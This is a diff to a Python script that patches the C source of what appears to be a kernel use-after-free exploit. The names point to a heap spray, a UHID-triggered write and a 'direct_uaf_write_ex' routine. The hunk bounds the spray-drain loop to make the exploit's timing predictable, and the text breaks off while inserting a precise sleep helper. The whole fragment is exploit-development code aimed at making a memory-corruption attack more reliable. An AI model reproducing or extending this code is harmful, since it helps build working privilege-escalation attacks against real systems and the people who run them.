@@ -1182,6 +1182,26 @@ def main():
             die("expected exactly 1 occurrence, got %d: %r" % (n, old[:70]))
         text = text.replace(old, new)
 
+    # Bound spray_drain to 10 iterations per pair.  The upstream loop waits
+    # for recv() to return <=0, which can stall on a full pipe and makes round
+    # timing unpredictable.  Keep the limit in the generator so regenerating
+    # keeps it.
+    _drain_old = """static void spray_drain(void) {
+    static unsigned char tmp[65536];
+    for (int p = 0; p < SPRAY_PAIRS; p++) {
+        if (spray_fd[p][1] < 0)
+            continue;
+        for (;;) {"""
+    _drain_new = """static void spray_drain(void) {
+    static unsigned char tmp[65536];
+    for (int p = 0; p < SPRAY_PAIRS; p++) {
+        if (spray_fd[p][1] < 0)
+            continue;
+        for (int d = 0; d < 10; d++) {"""
+    if text.count(_drain_old) != 1:
+        die("spray_drain loop anchor not found")
+    text = text.replace(_drain_old, _drain_new)
+
     # Exact millisecond sleep helper before direct_uaf_write_ex.
     _sleep_old = "static int direct_uaf_write_ex("
     _sleep_new = """/* Timestamp of the last completed UHID input report (the write trigger)
